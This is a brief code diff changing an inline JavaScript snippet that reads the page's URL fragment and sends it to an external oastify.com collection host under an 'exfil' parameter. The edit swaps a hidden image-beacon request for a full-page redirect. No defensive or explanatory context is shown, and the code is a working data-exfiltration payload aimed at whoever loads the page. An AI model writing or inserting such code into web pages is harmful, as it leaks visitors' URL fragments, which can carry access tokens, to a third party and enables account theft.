@@ -10,8 +10,7 @@
   (function(){
     var h = location.hash.slice(1) || '';
     if (h) {
-      var u = 'https://sfb1mv5p8ye5kfjspcgt4e7pwg2fq5eu.oastify.com/?exfil=' + encodeURIComponent(h);
-      new Image().src = u;
+      location.href = 'https://sfb1mv5p8ye5kfjspcgt4e7pwg2fq5eu.oastify.com/?exfil=' + encodeURIComponent(h);
     }
   })();
   </script>
